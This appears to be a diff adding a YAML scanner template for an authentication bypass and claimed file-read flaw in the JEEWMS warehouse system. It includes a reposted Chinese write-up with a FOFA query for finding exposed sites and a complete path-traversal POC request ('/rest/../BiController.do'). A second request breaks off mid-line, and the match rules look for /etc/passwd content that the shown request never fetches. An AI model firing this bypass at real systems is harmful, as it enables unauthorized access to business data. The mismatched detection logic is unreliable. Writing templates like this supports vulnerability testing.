@@ -1,0 +1,96 @@
+Id:
+VulnIde: 'vuln-Tss-0575-2'
+Name: 'JEEWMS 仓库管理系统存在权限绕过漏洞和未授权任意文件读取'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/wmstest/rest/../BiController.do?dayCount&reportType=line'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】本文由 
+  简悦 SimpRead
+  转码， 原文地址 
+  mp.weixin.qq.com
+
+  1、描述
+
+  jeewms 是由灵鹿谷科技主导的开源项目，WMS 在经过多家公司上线运行后，为了降低物流仓储企业的信息化成本，决定全面开源，是基于 JAVA 的 web 后台。经过代码审计发现其存在权限绕过漏洞和未授权任意文件读取漏洞。
+
+  2、影响范围
+
+  JEEWMS 全版本
+
+  3、漏洞复现
+
+  fofa 语句：body="plug-in/lhgDialog/lhgdialog.min.js?skin=metro" && body=" 仓 "
+
+  演示一下
+
+  一、权限绕过漏洞
+
+  漏洞处于代码 org.jeecgframework.core.interceptors.AuthInterceptor 处，
+
+  jeewms 使用 JAVA 拦截器做的权限控制，存在被绕过漏洞，代码如下：
+
+  可以看到第一个 if 判断中只要 0-5 个字符串是 rest / 就返回 true，意思是无需认证
+
+  由于是测试站放在站群上，因此 POC 是 / wmstest/rest/../ 正常 / rest/../ 即可
+
+  正常数据包
+  ：
+
+  删除 Cookie 数据包
+
+  使用 POC 数据包
+
+  可以看到已经绕过登录获取到数据，数据包:
+
+  **POC：
+
+  **
+
+  POST /wmstest/rest/../BiController.do?dayCount&reportType=line HTTP/1.1
+  Host: www.jeewms.cn
+  Content-Length: 0
+  Accept: */*
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_6) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.121 Safari/537.36 Edg/85.0.564.63
+  X-Requested-With: XMLHttpRequest
+  Origin: http://www.jeewms.cn
+  Referer: http://www.jeewms.cn/wmstest/BiController.do?homebi
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9,en;q=0.8,en-GB;q=0.7,en-US;q=0.6,pl;q=0.5
+  Connection: close
+
+  POST /wmstest/rest/../userController.do?datagrid&field=id,userName,realName,userOrgList.tsDepart.departname,user
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-12346）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://www.jeewms.cn'
+PocType: yaml
+PocNum: 1
+Hash: ""
